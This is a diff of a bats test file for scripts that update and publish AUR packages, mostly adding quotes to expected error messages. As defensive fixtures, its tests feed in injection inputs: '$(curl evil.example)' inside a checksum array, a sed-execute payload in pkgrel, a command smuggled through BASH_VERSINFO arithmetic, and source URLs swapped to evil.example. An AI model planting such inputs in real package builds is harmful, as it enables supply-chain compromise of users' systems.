@@ -298,7 +298,7 @@ current: '1.0.0'"
     make_aur_remote demo "$OLD" "$TEST_TMPDIR/old.SRCINFO"
     run "$TEST_TMPDIR/scripts/update-pkg.sh" demo 1.1.0 --prepare "$TEST_TMPDIR/out"
     [ "$status" -eq 0 ]
-    [[ "$output" == *"The AUR .SRCINFO of demo holds no pkgver to compare 1.1.0 with, so only current counts"* ]]
+    [[ "$output" == *"The AUR '.SRCINFO' of demo holds no 'pkgver' to compare 1.1.0 with, so only 'current' counts"* ]]
   done
 }
 
@@ -346,7 +346,7 @@ echo text of the AUR copy #'"
 
   run "$TEST_TMPDIR/scripts/update-pkg.sh" demo 1.1.0 --prepare "$TEST_TMPDIR/out"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"AUR PKGBUILD has lines the update cannot rewrite"* ]]
+  [[ "$output" == *"AUR 'PKGBUILD' has lines the update cannot rewrite"* ]]
   [[ "$output" == *"11: pkgver=1.0.0 _note='"* ]]
   [ ! -e "$TEST_TMPDIR/out/demo" ]
 }
@@ -563,7 +563,7 @@ current: 28+22"
 
   run "$TEST_TMPDIR/scripts/update-pkg.sh" jdk-temurin-ea-bin 28+23 --arch-out "" --prepare "$TEST_TMPDIR/out"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"The AUR PKGBUILD has pkgrel='1/;s/.*/true/e;#', which makepkg does not take"* ]]
+  [[ "$output" == *"The AUR 'PKGBUILD' has 'pkgrel' '1/;s/.*/true/e;#', which 'makepkg' does not take"* ]]
   [ ! -e "$ARCH_OUT_DIR" ]
 }
 
@@ -591,7 +591,7 @@ current: 28+22"
   git -C "$work" push -q "$AUR_REMOTE" master
   run "$TEST_TMPDIR/scripts/update-pkg.sh" jdk-temurin-ea-bin 28+23 --arch-out aarch64 --prepare "$TEST_TMPDIR/out"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"--arch-out needs one arch=(...) line of plain arch names in the PKGBUILD"* ]]
+  [[ "$output" == *"'--arch-out' needs one 'arch=(...)' line of plain arch names in the 'PKGBUILD'"* ]]
   [ ! -e "$ARCH_OUT_DIR" ]
 }
 
@@ -674,7 +674,7 @@ EOF
   archive_missing aarch64 28+23
   run "$TEST_TMPDIR/scripts/update-pkg.sh" jdk-temurin-ea-bin 28+23 --arch-out aarch64 --prepare "$TEST_TMPDIR/out"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"AUR PKGBUILD has more than checksums"* ]]
+  [[ "$output" == *"AUR 'PKGBUILD' has more than checksums"* ]]
   [[ "$output" == *"sha256sums_aarch64=('SKIP'"* ]]
   [ ! -e "$ARCH_OUT_DIR/PKGBUILD" ]
 }
@@ -685,11 +685,11 @@ EOF
   for value in 'a b!' AArch64 ' aarch64' x86_64 'aarch64 x86_64'; do
     run "$TEST_TMPDIR/scripts/update-pkg.sh" jdk-temurin-ea-bin 28+23 --arch-out "$value" --prepare "$TEST_TMPDIR/out"
     [ "$status" -eq 1 ]
-    [[ "$output" == *"--arch-out must name arches other than x86_64, separated by single spaces"* ]]
+    [[ "$output" == *"'--arch-out' must name arches other than 'x86_64', separated by single spaces"* ]]
   done
   run "$TEST_TMPDIR/scripts/update-pkg.sh" jdk-temurin-ea-bin 28+23 --arch-out aarch64
   [ "$status" -eq 1 ]
-  [[ "$output" == *"--arch-out needs --prepare"* ]]
+  [[ "$output" == *"'--arch-out' needs '--prepare'"* ]]
   [ ! -e "$TEST_TMPDIR/clone-urls" ]
 }
 
@@ -703,7 +703,7 @@ EOF
   done
   run "$TEST_TMPDIR/scripts/update-pkg.sh" jdk-temurin-ea-bin 28+23 --arch-out "${ARCH_ALL[*]}" --prepare "$TEST_TMPDIR/out"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"--arch-out would leave no arch in arch=()"* ]]
+  [[ "$output" == *"'--arch-out' would leave no arch in 'arch=()'"* ]]
   [ ! -e "$ARCH_OUT_DIR" ]
 }
 
@@ -829,11 +829,11 @@ current: '1.0.0'"
     make_aur_remote demo "$OLD" "$TEST_TMPDIR/old.SRCINFO"
     run "$TEST_TMPDIR/scripts/update-pkg.sh" demo "$new" --prepare "$TEST_TMPDIR/out"
     [ "$status" -eq 1 ]
-    [[ "$output" == *"The AUR PKGBUILD has $pb_ver-$pb_rel and its .SRCINFO 1.0.0-1, which the AUR shows; run makepkg --printsrcinfo > .SRCINFO in the AUR repo and push it"* ]]
+    [[ "$output" == *"The AUR 'PKGBUILD' has $pb_ver-$pb_rel and its '.SRCINFO' 1.0.0-1, which the AUR shows; run 'makepkg --printsrcinfo > .SRCINFO' in the AUR repo and push it"* ]]
     [ ! -e "$TEST_TMPDIR/out/demo" ]
     run "$TEST_TMPDIR/scripts/update-pkg.sh" demo "$new"
     [ "$status" -eq 1 ]
-    [[ "$output" == *"The AUR PKGBUILD has $pb_ver-$pb_rel and its .SRCINFO 1.0.0-1"* ]]
+    [[ "$output" == *"The AUR 'PKGBUILD' has $pb_ver-$pb_rel and its '.SRCINFO' 1.0.0-1"* ]]
     [ "$(git -C "$AUR_REMOTE" rev-parse HEAD)" = "$AUR_BASE" ]
     [ "$(pkg_get "$TEST_TMPDIR/packages/demo.yml" .current)" = "1.0.0" ]
   done
@@ -854,7 +854,7 @@ current: '1.0.0'"
     make_aur_remote demo "$OLD" "$TEST_TMPDIR/old.SRCINFO"
     run "$TEST_TMPDIR/scripts/update-pkg.sh" demo 2.1.0 --prepare "$TEST_TMPDIR/out"
     [ "$status" -eq 1 ]
-    [[ "$output" == *"The AUR PKGBUILD has 2.0.0-1 and its .SRCINFO 1.0.0-1, which the AUR shows"* ]]
+    [[ "$output" == *"The AUR 'PKGBUILD' has 2.0.0-1 and its '.SRCINFO' 1.0.0-1, which the AUR shows"* ]]
   done
 }
 
@@ -916,7 +916,7 @@ current: '1.0.0'"
 
   run "$TEST_TMPDIR/scripts/update-pkg.sh" demo 1.1.0 --prepare "$TEST_TMPDIR/out"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"No PKGBUILD found in AUR repo"* ]]
+  [[ "$output" == *"No 'PKGBUILD' found in AUR repo"* ]]
 }
 
 # Helper: demo 1.0.0 on the AUR with real checksums, a source check that
@@ -938,7 +938,7 @@ current: '1.0.0'"
 
   run "$TEST_TMPDIR/scripts/update-pkg.sh" demo 1.1.0 --prepare "$TEST_TMPDIR/out"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"updpkgsums failed, refusing to push stale checksums"* ]]
+  [[ "$output" == *"'updpkgsums' failed, refusing to push stale checksums"* ]]
   [ ! -e "$TEST_TMPDIR/out/demo" ]
 }
 
@@ -966,7 +966,7 @@ EOF
 
   run "$TEST_TMPDIR/scripts/update-pkg.sh" demo 1.1.0 --prepare "$TEST_TMPDIR/out"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"makepkg --printsrcinfo failed"* ]]
+  [[ "$output" == *"'makepkg --printsrcinfo' failed"* ]]
   [ ! -e "$TEST_TMPDIR/out/demo" ]
 }
 
@@ -1009,7 +1009,7 @@ current: '2025.04.03'"
 
   run "$TEST_TMPDIR/scripts/update-pkg.sh" demo 2026.09.10
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO changes no source URL and no checksum"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' changes no source URL and no checksum"* ]]
   [ "$(git -C "$AUR_REMOTE" rev-parse HEAD)" = "$AUR_BASE" ]
 }
 
@@ -1050,7 +1050,7 @@ current: '1.0.0'"
 
   run "$TEST_TMPDIR/scripts/update-pkg.sh" demo 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"line 8 does not follow the version as the PKGBUILD does"* ]]
+  [[ "$output" == *"line 8 does not follow the version as the 'PKGBUILD' does"* ]]
   [ "$(git -C "$AUR_REMOTE" rev-parse HEAD)" = "$AUR_BASE" ]
 }
 
@@ -1399,7 +1399,7 @@ current: '1.0.0'"
   cp "$work/PKGBUILD" "$work/.SRCINFO" "$PREPARED/"
   run "$TEST_TMPDIR/scripts/publish-pkg.sh" demo 1.1.0 "$PREPARED"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"The AUR PKGBUILD has 1.1.0-2 and its .SRCINFO 1.0.0-2, which the AUR shows"* ]]
+  [[ "$output" == *"The AUR 'PKGBUILD' has 1.1.0-2 and its '.SRCINFO' 1.0.0-2, which the AUR shows"* ]]
   [ "$(pkg_get "$TEST_TMPDIR/packages/demo.yml" .current)" = "1.0.0" ]
 }
 
@@ -1461,7 +1461,7 @@ current: '1.0.0'"
   sed -i 's|https://example.com/demo|https://evil.example/demo|' "$PREPARED/PKGBUILD"
   run "$TEST_TMPDIR/scripts/publish-pkg.sh" demo 1.1.0 "$PREPARED"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD changes lines outside pkgver, pkgrel and checksums"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' changes lines outside 'pkgver', 'pkgrel' and checksums"* ]]
   [ "$(git -C "$AUR_REMOTE" rev-parse HEAD)" = "$AUR_BASE" ]
   [ "$(pkg_get "$TEST_TMPDIR/packages/demo.yml" .current)" = "1.0.0" ]
 }
@@ -1472,7 +1472,7 @@ current: '1.0.0'"
             '$H4')"
   run "$TEST_TMPDIR/scripts/publish-pkg.sh" demo 1.1.0 "$PREPARED"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD adds comments or empty lines to the checksum arrays:"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' adds comments or empty lines to the checksum arrays:"* ]]
   [ "$(git -C "$AUR_REMOTE" rev-parse HEAD)" = "$AUR_BASE" ]
   [ "$(pkg_get "$TEST_TMPDIR/packages/demo.yml" .current)" = "1.0.0" ]
 }
@@ -1796,7 +1796,7 @@ provides_from_pkgver() {
   provides_from_pkgver demo=1.0.0
   run "$TEST_TMPDIR/scripts/publish-pkg.sh" demo 1.1.0 "$PREPARED"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO line 8 does not follow the version as the PKGBUILD does: provides = demo=1.0.0, expected provides = demo=1.1.0"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' line 8 does not follow the version as the 'PKGBUILD' does: provides = demo=1.0.0, expected provides = demo=1.1.0"* ]]
   [ "$(git -C "$AUR_REMOTE" rev-parse HEAD)" = "$(<"$PREPARED/base")" ]
 }
 
@@ -1903,7 +1903,7 @@ commit_aur_state() {
   setup_verify
   run "$TEST_TMPDIR/scripts/verify-pkg.sh" demo 1.2.0 "$PREPARED"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD has pkgver=1.1.0, expected 1.2.0"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' has pkgver=1.1.0, expected 1.2.0"* ]]
   [ ! -e "$TEST_TMPDIR/curl.args" ]
 }
 
@@ -1911,7 +1911,7 @@ commit_aur_state() {
   setup_verify
   run "$TEST_TMPDIR/scripts/verify-pkg.sh" demo 1.1.0 "$PREPARED" --asset ""
   [ "$status" -eq 1 ]
-  [[ "$output" == *"--asset needs a value"* ]]
+  [[ "$output" == *"'--asset' needs a value"* ]]
   run "$TEST_TMPDIR/scripts/verify-pkg.sh" demo 1.1.0 "$PREPARED" --dry-run
   [ "$status" -eq 1 ]
   [[ "$output" == *"Unknown option: --dry-run"* ]]
@@ -2026,7 +2026,7 @@ commit_aur_state() {
   cp "$work/PKGBUILD" "$work/.SRCINFO" "$PREPARED/"
   run "$TEST_TMPDIR/scripts/verify-pkg.sh" demo 1.1.0 "$PREPARED"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"The AUR PKGBUILD has 1.1.0-2 and its .SRCINFO 1.0.0-2, which the AUR shows"* ]]
+  [[ "$output" == *"The AUR 'PKGBUILD' has 1.1.0-2 and its '.SRCINFO' 1.0.0-2, which the AUR shows"* ]]
   [ ! -e "$TEST_TMPDIR/curl.args" ]
 }
 
@@ -2072,7 +2072,7 @@ commit_aur_state() {
   provides_from_pkgver demo=1.0.0
   run "$TEST_TMPDIR/scripts/verify-pkg.sh" demo 1.1.0 "$PREPARED"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO line 8 does not follow the version as the PKGBUILD does"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' line 8 does not follow the version as the 'PKGBUILD' does"* ]]
   [ ! -e "$TEST_TMPDIR/curl.args" ]
 }
 
@@ -2556,7 +2556,7 @@ use_source() {
   commit_aur_state "b2sums"
   run "$TEST_TMPDIR/scripts/verify-pkg.sh" demo 1.1.0 "$PREPARED"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"lists b2sums, the PKGBUILD does not"* ]]
+  [[ "$output" == *"lists b2sums, the 'PKGBUILD' does not"* ]]
 }
 
 @test "verify-pkg: refuses more checksums than sources" {
@@ -2712,7 +2712,7 @@ EOF
   prepare_arch 28+23 "aarch64 riscv64"
   run "$TEST_TMPDIR/scripts/publish-pkg.sh" jdk-temurin-ea-bin 28+23 "$PREPARED" --arch-out aarch64
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD has arch=('x86_64' 'powerpc64le'), expected arch=('x86_64' 'powerpc64le' 'riscv64')"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' has arch=('x86_64' 'powerpc64le'), expected arch=('x86_64' 'powerpc64le' 'riscv64')"* ]]
   [ "$(git -C "$AUR_REMOTE" rev-parse HEAD)" = "$AUR_BASE" ]
 }
 
@@ -2725,7 +2725,7 @@ EOF
   for line in 'arch=(x86_64 powerpc64le riscv64)' "arch=('x86_64' 'riscv64' 'powerpc64le')" "arch=('x86_64'  'powerpc64le' 'riscv64')"; do
     LINE="$line" awk '/^arch=/ { print ENVIRON["LINE"]; next } { print }' "$TEST_TMPDIR/PKGBUILD.prepared" >"$PREPARED/PKGBUILD"
     run "$TEST_TMPDIR/scripts/publish-pkg.sh" jdk-temurin-ea-bin 28+23 "$PREPARED" --arch-out aarch64
-    [ "$status" -eq 1 ] && [[ "$output" == *"Prepared PKGBUILD has $line, expected arch=('x86_64' 'powerpc64le' 'riscv64')"* ]] || {
+    [ "$status" -eq 1 ] && [[ "$output" == *"Prepared 'PKGBUILD' has $line, expected arch=('x86_64' 'powerpc64le' 'riscv64')"* ]] || {
       echo "taken: $line"
       return 1
     }
@@ -3037,7 +3037,7 @@ EOF
   prepare_arch 28+23 aarch64
   run "$TEST_TMPDIR/scripts/publish-pkg.sh" jdk-temurin-ea-bin 28+23 "$PREPARED"
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD changes lines outside pkgver, pkgrel and checksums"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' changes lines outside 'pkgver', 'pkgrel' and checksums"* ]]
   [ "$(git -C "$AUR_REMOTE" rev-parse HEAD)" = "$AUR_BASE" ]
 }
 
@@ -3069,7 +3069,7 @@ EOF
   sed -i 's/^\tpkgrel = 1$/\tpkgrel = 2/' "$PREPARED/.SRCINFO"
   run "$TEST_TMPDIR/scripts/publish-pkg.sh" jdk-temurin-ea-bin 28+23 "$PREPARED" --arch-out ""
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD has pkgrel=2, expected 1"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' has pkgrel=2, expected 1"* ]]
   [ "$(git -C "$AUR_REMOTE" rev-parse HEAD)" = "$AUR_BASE" ]
 }
 
@@ -3094,10 +3094,10 @@ EOF
     's/^\(\tsha256sums_aarch64 = \).*/\1SKIP/'
   )
   local -a reasons=(
-    "Prepared .SRCINFO puts aarch64 back with depends_aarch64 = zlib-evil in pkgbase = jdk-temurin-ea-bin, expected depends_aarch64 = zlib"
-    "Prepared .SRCINFO puts aarch64 back with source_aarch64 = https://evil.example/"
-    "Prepared .SRCINFO has 3 lines of aarch64, the commit of arch_out.aarch64 has 4"
-    "Prepared .SRCINFO puts aarch64 back with sha256sums_aarch64 = SKIP in pkgbase = jdk-temurin-ea-bin, expected sha256sums_aarch64 = a checksum"
+    "Prepared '.SRCINFO' puts aarch64 back with depends_aarch64 = zlib-evil in pkgbase = jdk-temurin-ea-bin, expected depends_aarch64 = zlib"
+    "Prepared '.SRCINFO' puts aarch64 back with source_aarch64 = https://evil.example/"
+    "Prepared '.SRCINFO' has 3 lines of aarch64, the commit of 'arch_out.aarch64' has 4"
+    "Prepared '.SRCINFO' puts aarch64 back with sha256sums_aarch64 = SKIP in pkgbase = jdk-temurin-ea-bin, expected sha256sums_aarch64 = a checksum"
   )
   local i
   setup_arch_prepare x86_64 powerpc64le riscv64
@@ -3122,7 +3122,7 @@ EOF
   cp "$TEST_TMPDIR/SRCINFO.moved" "$PREPARED/.SRCINFO"
   run "$TEST_TMPDIR/scripts/publish-pkg.sh" jdk-temurin-ea-bin 28+24 "$PREPARED" --arch-out ""
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared .SRCINFO puts aarch64 back with sha256sums_aarch64 = $(arch_sum aarch64 28+24) in pkgname = jdk-temurin-ea-bin, expected "*" in pkgbase = jdk-temurin-ea-bin"* ]]
+  [[ "$output" == *"Prepared '.SRCINFO' puts aarch64 back with sha256sums_aarch64 = $(arch_sum aarch64 28+24) in pkgname = jdk-temurin-ea-bin, expected "*" in pkgbase = jdk-temurin-ea-bin"* ]]
   [ "$(git -C "$AUR_REMOTE" rev-parse HEAD)" = "$AUR_BASE" ]
 }
 
@@ -3133,7 +3133,7 @@ EOF
   sed -i 's/^\tsha256sums_aarch64 = .*/\tsha256sums_aarch64 = SKIP/' "$PREPARED/.SRCINFO"
   run "$TEST_TMPDIR/scripts/publish-pkg.sh" jdk-temurin-ea-bin 28+24 "$PREPARED" --arch-out ""
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD puts aarch64 back with other checksum arrays than the commit of arch_out.aarch64"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' puts aarch64 back with other checksum arrays than the commit of 'arch_out.aarch64'"* ]]
   [ "$(git -C "$AUR_REMOTE" rev-parse HEAD)" = "$AUR_BASE" ]
 }
 
@@ -3145,7 +3145,7 @@ EOF
   GONE="$gone" yq -i '.arch_out.aarch64 = strenv(GONE)' "$TEST_TMPDIR/packages/jdk-temurin-ea-bin.yml"
   run "$TEST_TMPDIR/scripts/publish-pkg.sh" jdk-temurin-ea-bin 28+24 "$PREPARED" --arch-out ""
   [ "$status" -eq 1 ]
-  [[ "$output" == *"The commit of arch_out.aarch64 is not in the AUR repo: $gone"* ]]
+  [[ "$output" == *"The commit of 'arch_out.aarch64' is not in the AUR repo: $gone"* ]]
   [ "$(git -C "$AUR_REMOTE" rev-parse HEAD)" = "$AUR_BASE" ]
 }
 
@@ -3156,25 +3156,25 @@ EOF
   for value in 'aarch64;x' x86_64 'aarch64 x86_64'; do
     run "$TEST_TMPDIR/scripts/publish-pkg.sh" jdk-temurin-ea-bin 28+23 "$PREPARED" --arch-out "$value"
     [ "$status" -eq 1 ]
-    [[ "$output" == *"--arch-out must name arches other than x86_64, separated by single spaces"* ]]
+    [[ "$output" == *"'--arch-out' must name arches other than 'x86_64', separated by single spaces"* ]]
   done
   run "$TEST_TMPDIR/scripts/publish-pkg.sh" jdk-temurin-ea-bin 28+23 "$PREPARED" --arch-out
   [ "$status" -eq 1 ]
-  [[ "$output" == *"--arch-out needs a list of arches, which may be empty"* ]]
+  [[ "$output" == *"'--arch-out' needs a list of arches, which may be empty"* ]]
   [ "$(git -C "$AUR_REMOTE" rev-parse HEAD)" = "$AUR_BASE" ]
 }
 
 @test "verify-pkg: needs a list after --arch-out" {
   run "$TEST_TMPDIR/scripts/verify-pkg.sh" demo 1.0.0 "$TEST_TMPDIR/out/demo" --arch-out
   [ "$status" -eq 1 ]
-  [[ "$output" == *"--arch-out needs a list of arches, which may be empty"* ]]
+  [[ "$output" == *"'--arch-out' needs a list of arches, which may be empty"* ]]
 }
 
 @test "prepared_arch_words: needs one plain arch line in the AUR PKGBUILD" {
   printf '%s\n' "pkgname=demo" "arch=('x86_64'" "  'aarch64')" >"$TEST_TMPDIR/aur.PKGBUILD"
   run prepared_arch_words "$TEST_TMPDIR" "$TEST_TMPDIR/aur.PKGBUILD" "$TEST_TMPDIR/aur.PKGBUILD" "$TEST_TMPDIR/demo.yml" aarch64
   [ "$status" -eq 1 ]
-  [[ "$output" == *"--arch-out needs one arch=(...) line of plain arch names in the PKGBUILD"* ]]
+  [[ "$output" == *"'--arch-out' needs one 'arch=(...)' line of plain arch names in the 'PKGBUILD'"* ]]
 }
 
 @test "_git_source_sum: refuses a fetched source that git archive cannot read" {
@@ -3205,7 +3205,7 @@ EOF
   mock_arch_downloads
   run "$TEST_TMPDIR/scripts/verify-pkg.sh" jdk-temurin-ea-bin 28+23 "$PREPARED" --arch-out x86_64
   [ "$status" -eq 1 ]
-  [[ "$output" == *"--arch-out must name arches other than x86_64, separated by single spaces: 'x86_64'"* ]]
+  [[ "$output" == *"'--arch-out' must name arches other than 'x86_64', separated by single spaces: 'x86_64'"* ]]
   [ ! -s "$TEST_TMPDIR/downloads.log" ]
 }
 
@@ -3285,7 +3285,7 @@ current: '1.0.0'"
   [ ! -e "$TEST_TMPDIR/update-pkg.sh.args" ]
   [ "$(cat "$TEST_TMPDIR/out/status/fine")" = "up_to_date" ]
   [ "$(cat "$TEST_TMPDIR/out/status/broken")" = "check_failed: API down" ]
-  [ "$(cat "$TEST_TMPDIR/out/status/unchecked")" = "check_failed: not checked before --prepare" ]
+  [ "$(cat "$TEST_TMPDIR/out/status/unchecked")" = "check_failed: not checked before '--prepare'" ]
   [ "$(failed_statuses "$TEST_TMPDIR/out/status")" = "2" ]
 }
 
@@ -4354,7 +4354,7 @@ current: '1.0.0'"
   [ "$status" -eq 0 ]
   [ ! -e "$TEST_TMPDIR/publish-pkg.sh.args" ]
   [ "$(cat "$TEST_TMPDIR/.status/pkg")" = "new_version: 2.0.0" ]
-  [[ "$output" == *"pkg: publish ran out of its 0 minutes in this run"* ]]
+  [[ "$output" == *"pkg: 'publish' ran out of its 0 minutes in this run"* ]]
   [ "$(failed_statuses "$TEST_TMPDIR/.status")" = "0" ]
   # update-readme.sh runs after it in the same job
   run env AURTOMATOR_PUBLISH_BUDGET=600 AURTOMATOR_README_BUDGET=600 "$TEST_TMPDIR/scripts/check-all.sh" --publish "$TEST_TMPDIR/out"
@@ -4808,7 +4808,7 @@ current: '1.0.0'"
     for value in "BASH_VERSINFO[\$(touch $TEST_TMPDIR/pwned)]" 010 1.5 -1 1000000 " 5"; do
       run env "$name=$value" "$TEST_TMPDIR/scripts/check-all.sh"
       [ "$status" -eq 1 ]
-      [[ "$output" == *"$name must be a whole number of seconds from 0 to 999999: "* ]] || {
+      [[ "$output" == *"'$name' must be a whole number of seconds from 0 to 999999: "* ]] || {
         echo "taken for $name: $value"
         return 1
       }
@@ -4825,13 +4825,13 @@ current: '1.0.0'"
   for value in "BASH_VERSINFO[\$(touch $TEST_TMPDIR/pwned)]" 1.5; do
     AURTOMATOR_RETRY_DELAY=$value run aur_clone https://aur.archlinux.org/demo.git "$TEST_TMPDIR/clone"
     [ "$status" -eq 1 ]
-    [[ "$output" == *"AURTOMATOR_RETRY_DELAY must be a whole number of seconds from 0 to 999999: "* ]]
+    [[ "$output" == *"'AURTOMATOR_RETRY_DELAY' must be a whole number of seconds from 0 to 999999: "* ]]
     AURTOMATOR_CLONE_DELAY=$value run aur_clone ssh://aur@aur.archlinux.org/demo.git "$TEST_TMPDIR/clone"
     [ "$status" -eq 1 ]
-    [[ "$output" == *"AURTOMATOR_CLONE_DELAY must be a whole number of seconds from 0 to 999999: "* ]]
+    [[ "$output" == *"'AURTOMATOR_CLONE_DELAY' must be a whole number of seconds from 0 to 999999: "* ]]
     AURTOMATOR_RETRY_DELAY=$value run aur_commit_push "$TEST_TMPDIR/clone" 1.0 github-release
     [ "$status" -eq 1 ]
-    [[ "$output" == *"AURTOMATOR_RETRY_DELAY must be a whole number of seconds from 0 to 999999: "* ]]
+    [[ "$output" == *"'AURTOMATOR_RETRY_DELAY' must be a whole number of seconds from 0 to 999999: "* ]]
   done
   [ ! -e "$TEST_TMPDIR/clone" ]
   [ ! -e "$TEST_TMPDIR/pwned" ]
@@ -5281,7 +5281,7 @@ current: '1.0.0'"
   [ ! -e "$TEST_TMPDIR/verify-pkg.sh.args" ]
   [ ! -e "$TEST_TMPDIR/out/prepared/pkg" ]
   [ "$(cat "$TEST_TMPDIR/out/status/_unverified")" = pkg ]
-  [[ "$output" == *"pkg: verify ran out of its 0 minutes in this run"* ]]
+  [[ "$output" == *"pkg: 'verify' ran out of its 0 minutes in this run"* ]]
 }
 
 # bash takes SECONDS from the environment, as the time the shell has run
@@ -5292,7 +5292,7 @@ current: '1.0.0'"
   [ "$status" -eq 0 ]
   [ ! -e "$TEST_TMPDIR/verify-pkg.sh.args" ]
   [ "$(cat "$TEST_TMPDIR/out/status/_unverified")" = pkg ]
-  [[ "$output" == *"pkg: verify ran out of its 20 minutes in this run"* ]]
+  [[ "$output" == *"pkg: 'verify' ran out of its 20 minutes in this run"* ]]
   # Each run of verify writes the list anew
   setup_check_verify
   run env SECONDS=1100 "$TEST_TMPDIR/scripts/check-all.sh" --verify "$TEST_TMPDIR/out"
@@ -6389,7 +6389,7 @@ make_unpushable_repo() {
   sed -i 's|https://example.com/demo|https://evil.example/demo|' "$NEW"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"outside pkgver, pkgrel and checksums"* ]]
+  [[ "$output" == *"outside 'pkgver', 'pkgrel' and checksums"* ]]
 }
 
 @test "check_prepared_pkgbuild: rejects a command in a checksum array" {
@@ -6397,7 +6397,7 @@ make_unpushable_repo() {
   write_pkgbuild "$NEW" 1.1.0 1 "sha256sums=('$H3' \$(curl evil.example))"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD has more than checksums, comments and line continuations in a checksum array"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' has more than checksums, comments and line continuations in a checksum array"* ]]
 }
 
 @test "check_prepared_pkgbuild: rejects text after a checksum array" {
@@ -6405,7 +6405,7 @@ make_unpushable_repo() {
   write_pkgbuild "$NEW" 1.1.0 1 "sha256sums=('$H3' '$H4'); curl evil.example"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD has more than checksums, comments and line continuations in a checksum array"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' has more than checksums, comments and line continuations in a checksum array"* ]]
 }
 
 @test "check_prepared_pkgbuild: rejects a SKIP where the AUR had a hash" {
@@ -6468,7 +6468,7 @@ make_unpushable_repo() {
             '$H4')"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD adds comments or empty lines to the checksum arrays:"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' adds comments or empty lines to the checksum arrays:"* ]]
   [[ "$output" == *"  '# Maintainer: Mallory <mallory@example.org>'"* ]]
 }
 
@@ -6487,7 +6487,7 @@ make_unpushable_repo() {
             '$H4')"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD adds comments or empty lines to the checksum arrays:"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' adds comments or empty lines to the checksum arrays:"* ]]
   [[ "$output" == *"  ''"* ]]
 }
 
@@ -6517,7 +6517,7 @@ make_unpushable_repo() {
   write_pkgbuild "$NEW" 1.1.0 1 "sha256sums=('SKIP' 'SKIP') \\"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD has more than checksums, comments and line continuations in a checksum array"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' has more than checksums, comments and line continuations in a checksum array"* ]]
 }
 
 # bash reads an escaped space there, so the # is part of a word
@@ -6527,7 +6527,7 @@ make_unpushable_repo() {
             'SKIP')"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD has more than checksums, comments and line continuations in a checksum array"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' has more than checksums, comments and line continuations in a checksum array"* ]]
 }
 
 # bash starts no comment right after the closing parenthesis
@@ -6536,7 +6536,7 @@ make_unpushable_repo() {
   write_pkgbuild "$NEW" 1.1.0 1 "sha256sums=('SKIP' 'SKIP')# c"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD has more than checksums, comments and line continuations in a checksum array"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' has more than checksums, comments and line continuations in a checksum array"* ]]
 }
 
 @test "check_prepared_pkgbuild: rejects a changed number of checksums" {
@@ -6544,7 +6544,7 @@ make_unpushable_repo() {
   write_pkgbuild "$NEW" 1.1.0 1 "sha256sums=('$H3')"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
-  [[ "$output" == *"Prepared PKGBUILD changes the checksum arrays"* ]]
+  [[ "$output" == *"Prepared 'PKGBUILD' changes the checksum arrays"* ]]
 }
 
 @test "check_prepared_pkgbuild: rejects an AUR pkgver= line with more than one value and a comment" {
@@ -6556,7 +6556,7 @@ pkgver=1.1.0
 echo text of the AUR copy #'"
   run check_prepared_pkgbuild "$OLD" "$NEW" 1.1.0
   [ "$status" -eq 1 ]
